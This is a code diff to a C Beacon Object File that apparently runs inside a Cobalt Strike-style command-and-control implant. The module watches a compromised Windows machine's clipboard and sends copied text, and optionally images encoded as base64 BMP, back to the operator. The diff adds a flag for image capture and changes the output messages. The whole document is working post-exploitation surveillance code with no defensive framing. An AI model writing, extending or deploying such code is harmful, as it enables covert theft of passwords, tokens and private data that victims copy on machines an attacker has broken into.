@@ -1,7 +1,7 @@
 #include <windows.h> 
 #include "beacon.h"
 
-VOID CaptureClipboard() {
+VOID CaptureClipboard(int captureImg) {
 
     if (!OpenClipboard(NULL)) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Failed to open clipboard: %lu\n", GetLastError());
@@ -31,7 +31,7 @@ VOID CaptureClipboard() {
             WideCharToMultiByte(CP_UTF8, 0, pWide, -1, utf8Buf, utf8Len, NULL, NULL);
             utf8Buf[utf8Len - 1] = '\n';
             utf8Buf[utf8Len] = '\0';
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved text from clipboard:\n\n");
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n\n", utf8Len);
             BeaconOutput(CALLBACK_OUTPUT, utf8Buf, utf8Len);
             BeaconWakeup();
             HeapFree(GetProcessHeap(), 0, utf8Buf);
@@ -68,7 +68,7 @@ VOID CaptureClipboard() {
                 WideCharToMultiByte(CP_UTF8, 0, pWide, -1, utf8Buf, utf8Len, NULL, NULL);
                 utf8Buf[utf8Len - 1] = '\n';
                 utf8Buf[utf8Len] = '\0';
-                BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved text from clipboard:\n\n");
+                BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n\n", utf8Len);
                 BeaconOutput(CALLBACK_OUTPUT, utf8Buf, utf8Len);
                 BeaconWakeup();
                 HeapFree(GetProcessHeap(), 0, utf8Buf);
@@ -80,7 +80,7 @@ VOID CaptureClipboard() {
     }
 
     // Image, encoded as base64 BMP
-    else if (IsClipboardFormatAvailable(CF_DIB)){
+    else if (IsClipboardFormatAvailable(CF_DIB) && captureImg != 0){
 
         HANDLE hData = GetClipboardData(CF_DIB);
         if (!hData){
@@ -96,19 +96,19 @@ VOID CaptureClipboard() {
             CloseClipboard();
             return;
         }
-
+        
         BITMAPINFOHEADER* bih = (BITMAPINFOHEADER*)pDib;
-
+        
         DWORD paletteSize = 0;
         if (bih->biBitCount <= 8)
             paletteSize = (bih->biClrUsed ? bih->biClrUsed : (1 << bih->biBitCount)) * sizeof(RGBQUAD);
-
+            
         if (bih->biCompression == BI_BITFIELDS)
             paletteSize += 3 * sizeof(DWORD);
-
+            
         if (bih->biSizeImage == 0)
-            bih->biSizeImage = (DWORD)dibSize - sizeof(BITMAPINFOHEADER) - paletteSize;
-
+        bih->biSizeImage = (DWORD)dibSize - sizeof(BITMAPINFOHEADER) - paletteSize;
+        
         DWORD pixelOffset = sizeof(BITMAPFILEHEADER) + sizeof(BITMAPINFOHEADER) + paletteSize;
         SIZE_T totalSize  = sizeof(BITMAPFILEHEADER) + dibSize;
 
@@ -147,8 +147,8 @@ VOID CaptureClipboard() {
             b64Buf[j] = '\n';
             b64Buf[j + 1] = '\0';
 
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved image from clipboard:\n");
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Decode using: echo -n \"<base64>\" | base64 -d > clipboard.bmp\n\n");
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents:\n");
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] Decode image using: echo -n \"<base64>\" | base64 -d > clipboard.bmp\n\n");
             BeaconOutput(CALLBACK_OUTPUT, b64Buf, (int)(j + 1));
             HeapFree(GetProcessHeap(), 0, b64Buf);
         }
@@ -169,6 +169,7 @@ VOID go(char* args, int argc) {
     
     BeaconDataParse(&parser, args, argc); 
     int interval = BeaconDataInt(&parser); 
+    int captureImg = BeaconDataInt(&parser); 
     HANDLE hStop = BeaconGetStopJobEvent();  
     
     DWORD status = {0}; 
@@ -181,14 +182,13 @@ VOID go(char* args, int argc) {
         if (curr != prev) {
             prev = curr;  
             BeaconPrintf(CALLBACK_OUTPUT, "[+] Clipboard change detected.\n"); 
-            CaptureClipboard(); 
+            CaptureClipboard(captureImg); 
             BeaconWakeup(); 
         } 
         
         status = WaitForSingleObject(hStop, interval * 1000); 
         if (status == WAIT_OBJECT_0)  // Job cancelled 
             break; 
-    
         if (status != WAIT_TIMEOUT)
             break;   
 
